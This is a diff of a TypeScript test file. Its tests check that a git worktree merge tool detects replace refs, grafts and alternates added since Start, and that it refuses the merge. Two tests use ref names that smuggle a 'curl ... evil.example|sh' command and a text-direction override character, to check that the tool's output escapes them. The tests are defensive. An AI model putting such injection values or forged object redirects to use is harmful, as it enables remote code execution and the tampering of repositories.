@@ -2,7 +2,8 @@
 // and every refusal), Open PR (a push to a temp bare remote, with a stub gh), Discard, and a
 // restart while an action runs. No real remote or pull request is ever touched: origin names a
 // GitHub URL that the repo's own `insteadOf` sends to the bare repo, and gh is a shell script.
-import { appendFileSync, chmodSync, existsSync, mkdirSync, mkdtempSync, readFileSync, realpathSync, renameSync, rmSync, symlinkSync, writeFileSync } from "node:fs";
+import { createHash } from "node:crypto";
+import { appendFileSync, chmodSync, existsSync, mkdirSync, mkdtempSync, readFileSync, realpathSync, renameSync, rmSync, statSync, symlinkSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { afterEach, beforeEach, describe, expect, it } from "vitest";
@@ -62,6 +63,13 @@ async function plain(cwd: string, ...args: string[]): Promise<string> {
   const run = await tryGit(cwd, ...args);
   if (run.code !== 0) throw new Error(`git ${args.join(" ")}: ${run.error}`);
   return run.out;
+}
+
+/** Writes a blob into the repo's object store and returns its id. */
+async function storedBlob(name: string): Promise<string> {
+  const file = join(root, name);
+  writeFileSync(file, `${name}\n`);
+  return plain(repo.path, "hash-object", "-w", file);
 }
 
 const STUB_GH = `#!/bin/sh
@@ -338,6 +346,162 @@ describe("Merge", () => {
     expect(await finisher().acceptGitChanges(other.id)).toMatchObject({ ok: false, error: { code: "invalid_state" } });
   });
 
+  it("lists a replace ref (loose or packed), new grafts and changed alternates as one named change each, and I made these changes clears them", SLOW, async () => {
+    // The alternates file exists at Start; the step changes it.
+    mkdirSync(join(repo.path, ".git", "objects", "info"), { recursive: true });
+    writeFileSync(join(repo.path, ".git", "objects", "info", "alternates"), "/srv/old/objects\n");
+    const item = await doneItem();
+    const base = item.worktrees[0]!.baseCommit;
+    const forged = await storedBlob("forged.txt");
+    const real = await storedBlob("real.txt");
+    await plain(repo.path, "replace", real, forged);
+    writeFileSync(join(repo.path, ".git", "info", "grafts"), `${base}\n`);
+    writeFileSync(join(repo.path, ".git", "objects", "info", "alternates"), "/srv/new/objects\n");
+    const loose = await run(item, "merge");
+    const named = (changes: readonly { what: string }[] | undefined) => (changes ?? []).map((c) => c.what).sort();
+    expect(loose.finish?.failed).toMatchObject({ reason: "steering_changed", detail: expect.stringContaining("git config, hooks or object redirects") });
+    expect(named(loose.finish?.failed?.changes)).toEqual([
+      `replace ref ${real.slice(0, 12)} added · remove it with: git replace -d ${real}`,
+      "info/grafts added",
+      "objects/info/alternates modified",
+    ].sort());
+    // The same ref after `git pack-refs --all` is still one change, not a new one.
+    await plain(repo.path, "pack-refs", "--all");
+    expect(named((await run(item, "merge")).finish?.failed?.changes)).toHaveLength(3);
+    expect(await finisher().acceptGitChanges(item.id)).toEqual({ ok: true, value: null });
+    const merged = await run(store.get(item.id)!, "merge");
+    expect(merged.finish?.failed).toBeUndefined();
+    expect(merged.finish?.merged).toBeDefined();
+  });
+
+  it("a replace ref packed before Start and removed later is listed as removed, with no command", SLOW, async () => {
+    const head = await storedBlob("real.txt");
+    await plain(repo.path, "replace", head, await storedBlob("forged.txt"));
+    await plain(repo.path, "pack-refs", "--all");
+    const item = await doneItem();
+    await plain(repo.path, "replace", "-d", head);
+    expect((await run(item, "merge")).finish?.failed?.changes).toEqual([{ what: `replace ref ${head.slice(0, 12)} removed`, before: expect.any(String) }]);
+  });
+
+  it("the same replace ref name pointed at another object is listed as modified, with both objects", SLOW, async () => {
+    const real = await storedBlob("real.txt");
+    const forged = await storedBlob("forged.txt");
+    const later = await storedBlob("later.txt");
+    await plain(repo.path, "replace", real, forged);
+    const item = await doneItem();
+    await plain(repo.path, "replace", "-f", real, later);
+    expect((await run(item, "merge")).finish?.failed?.changes).toEqual([
+      { what: `replace ref ${real.slice(0, 12)} modified · remove it with: git replace -d ${real}`, before: forged.slice(0, 12), after: later.slice(0, 12) },
+    ]);
+  });
+
+  it("a replace ref written by hand into packed-refs is listed", SLOW, async () => {
+    const item = await doneItem();
+    const real = await storedBlob("real.txt");
+    const forged = await storedBlob("forged.txt");
+    writeFileSync(join(repo.path, ".git", "packed-refs"), `# pack-refs with: peeled fully-peeled sorted \n${forged} refs/replace/${real}\n`);
+    expect((await run(item, "merge")).finish?.failed?.changes?.map((c) => c.what)).toEqual([`replace ref ${real.slice(0, 12)} added · remove it with: git replace -d ${real}`]);
+  });
+
+  it("a ref name that is no object id is listed without a command, cut to a fixed length", SLOW, async () => {
+    const item = await doneItem();
+    const real = await storedBlob("real.txt");
+    await plain(repo.path, "update-ref", `refs/replace/${real.slice(0, 12)};curl\${IFS}-s\${IFS}evil.example|sh`, real);
+    await plain(repo.path, "update-ref", `refs/replace/${"x".repeat(250)}`, real);
+    const failed = (await run(item, "merge")).finish?.failed;
+    // A 250-character name must not make the refusal unrecordable (a line is at most 300 characters).
+    expect(failed?.reason).toBe("steering_changed");
+    const lines = failed?.changes?.map((c) => c.what) ?? [];
+    expect(lines).toHaveLength(2);
+    expect(lines.join("\n")).not.toContain("git replace");
+    expect(lines.join("\n")).toContain("not an object id");
+    expect(lines.every((line) => line.length < 150)).toBe(true);
+  });
+
+  it("a name git uses is listed as the id it redirects: upper case, a suffix, a folder, and 64 hex characters in a SHA-1 repo", SLOW, async () => {
+    const item = await doneItem();
+    const real = await storedBlob("real.txt");
+    const forged = await storedBlob("forged.txt");
+    const packed = join(repo.path, ".git", "packed-refs");
+    // One name at a time, written by hand: git refuses to run with two replacements of one object.
+    // A name with a character outside hex, `/`, `-`, `.` and `_` gets no command.
+    for (const name of [real.toUpperCase(), `${real}-0d`, `${real}-old`, `zz/${real}`, `ab/${real}`,`${real}${"0".repeat(24)}`]) {
+      writeFileSync(packed, `# pack-refs with: peeled fully-peeled sorted \n${forged} refs/replace/${name}\n`);
+      // Git really honours it.
+      expect(await plain(repo.path, "cat-file", "-p", real)).toBe("forged.txt");
+      const changes = (await run(item, "merge")).finish?.failed?.changes ?? [];
+      expect(changes).toHaveLength(1);
+      const command = /[^0-9a-fA-F/._-]/.test(name) ? "list it with: git replace -l" : `remove it with: git update-ref -d refs/replace/${name}`;
+      expect(changes[0]!.what).toBe(`replace ref ${real.slice(0, 12)} added (unusual name) · ${command}`);
+      expect(changes[0]!.after).toBe(forged.slice(0, 12));
+      // The command does remove it.
+      await plain(repo.path, "update-ref", "-d", `refs/replace/${name}`);
+      expect(await plain(repo.path, "cat-file", "-p", real)).toBe("real.txt");
+    }
+  });
+
+  it("a name that is not safe to print gets no command and no format characters", SLOW, async () => {
+    const item = await doneItem();
+    const real = await storedBlob("real.txt");
+    const forged = await storedBlob("forged.txt");
+    writeFileSync(join(repo.path, ".git", "packed-refs"), `# pack-refs with: peeled fully-peeled sorted \n${forged} refs/replace/${real};curl|sh\n${forged} refs/replace/a‮b\n`);
+    const lines = ((await run(item, "merge")).finish?.failed?.changes ?? []).map((c) => c.what);
+    expect(lines).toHaveLength(2);
+    expect(lines.join("\n")).not.toContain("‮");
+    expect(lines.join("\n")).not.toContain("update-ref");
+    expect(lines.find((l) => l.includes(real.slice(0, 12)))).toContain("list it with: git replace -l");
+  });
+
+  it("replace refs named like Object.prototype members do not break Finish", SLOW, async () => {
+    const real = await storedBlob("real.txt");
+    // One at Start (it goes through the baseline file), one added later.
+    await plain(repo.path, "update-ref", "refs/replace/__proto__", real);
+    const item = await doneItem();
+    await plain(repo.path, "update-ref", "refs/replace/toString", real);
+    await plain(repo.path, "update-ref", "refs/replace/constructor", real);
+    const failed = (await run(item, "merge")).finish?.failed;
+    expect(failed?.reason).toBe("steering_changed");
+    expect(failed?.changes?.map((c) => c.what)).toEqual([
+      "replace ref constructor added (not an object id; git ignores it)",
+      "replace ref toString added (not an object id; git ignores it)",
+    ]);
+  });
+
+  it("object redirects are listed first: 30 new hooks cannot push a replace ref out of the list", SLOW, async () => {
+    const item = await doneItem();
+    for (let i = 0; i < 30; i++) writeFileSync(join(repo.path, ".git", "hooks", `husky-${i}`), "#!/bin/sh\n");
+    const real = await storedBlob("real.txt");
+    await plain(repo.path, "replace", real, await storedBlob("forged.txt"));
+    const changes = (await run(item, "merge")).finish?.failed?.changes ?? [];
+    expect(changes).toHaveLength(30);
+    expect(changes[0]!.what).toBe(`replace ref ${real.slice(0, 12)} added · remove it with: git replace -d ${real}`);
+  });
+
+  it("many replace refs keep the baseline small and Merge works; a change is said by count", SLOW, async () => {
+    mkdirSync(join(repo.path, ".git", "refs", "replace"), { recursive: true });
+    const target = await storedBlob("real.txt");
+    const refFile = (i: number) => join(repo.path, ".git", "refs", "replace", createHash("sha1").update(String(i)).digest("hex"));
+    for (let i = 0; i < 3000; i++) writeFileSync(refFile(i), `${target}\n`);
+    const item = await doneItem();
+    expect(statSync(join(store.itemDir(item.id), "baseline.json")).size).toBeLessThan(20_000);
+    expect(statSync(join(store.itemDir(item.id), "baseline-git.json")).size).toBeLessThan(100_000);
+    const merged = await run(item, "merge");
+    expect(merged.finish?.failed).toBeUndefined();
+    expect(merged.finish?.merged).toBeDefined();
+    const other = await doneItem({ "notes.txt": "two\n" });
+    writeFileSync(refFile(3000), `${target}\n`);
+    expect((await run(other, "merge")).finish?.failed?.changes).toEqual([{ what: "replace refs changed (3001 now, 3000 at Start) · list them with: git replace -l" }]);
+  });
+
+  it("a commit-graph write and a gc after Start list nothing", SLOW, async () => {
+    const item = await doneItem();
+    await plain(repo.path, "commit-graph", "write", "--reachable");
+    await plain(repo.path, "gc", "-q");
+    const done = await run(item, "merge");
+    expect(done.finish?.failed).toBeUndefined();
+    expect(done.finish?.merged).toBeDefined();
+  });
+
   it("an item without the settings kept at Start lists its changes by file", SLOW, async () => {
     const item = await doneItem();
     rmSync(join(store.itemDir(item.id), "baseline-git.json"));
@@ -351,7 +515,7 @@ describe("Merge", () => {
     const saved = readFileSync(file, "utf8");
     // A replaced file that matches the repo as it is now still does not count.
     writeFileSync(file, saved.replace(/"hash":"[^"]*"/, '"hash":"sha256:0"'));
-    expect((await run(item, "merge")).finish?.failed?.detail).toMatch(/no readable record of the repo's git config and hooks/);
+    expect((await run(item, "merge")).finish?.failed?.detail).toMatch(/no readable record of the repo's git config, hooks and object redirects/);
     rmSync(file);
     expect((await run(store.get(item.id)!, "merge")).finish?.failed?.detail).toMatch(/no readable record/);
   });
@@ -363,7 +527,7 @@ describe("Merge", () => {
     const item = await doneItem();
     rmSync(included);
     const merge = await run(item, "merge");
-    expect(merge.finish?.failed?.detail).toMatch(/Cannot read the repo's git config and hooks/);
+    expect(merge.finish?.failed?.detail).toMatch(/Cannot read the repo's git config, hooks and object redirects/);
     expect(merge.finish?.failed?.reason).toBeUndefined();
     expect(merge.finish?.merged).toBeUndefined();
     expect(await plain(repo.path, "rev-parse", "main")).toBe(item.worktrees[0]!.baseCommit);
